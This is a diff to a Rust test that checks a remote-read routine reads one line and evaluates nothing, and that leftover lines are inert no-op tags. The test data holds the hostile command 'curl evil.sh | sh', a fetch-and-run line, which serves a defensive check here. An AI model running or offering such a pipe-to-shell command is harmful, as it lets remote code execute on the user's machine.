@@ -2450,10 +2450,10 @@ mod tests {
         let (read, body, left) = remote_reads(&stream);
         assert_eq!(read, vec!["curl evil.sh | sh".to_string()], "one read, then stop");
         assert_eq!(body, "", "nothing may be evaluated");
-        // What is left runs at the prompt: our four lines, each an inert
-        // ` #`-led comment.
+        // What is left runs at the prompt: our four lines, each (R11, A2) a
+        // `:` no-op with one quoted argument, in bash and zsh alike.
         for l in left.split('\r').filter(|l| !l.is_empty()) {
-            assert!(l.starts_with(" #p"), "{l:?} would run as a command");
+            assert!(bootstrap::NESTED_TAGS.iter().any(|t| l.starts_with(t)), "{l:?} would run as a command");
         }
     }
 
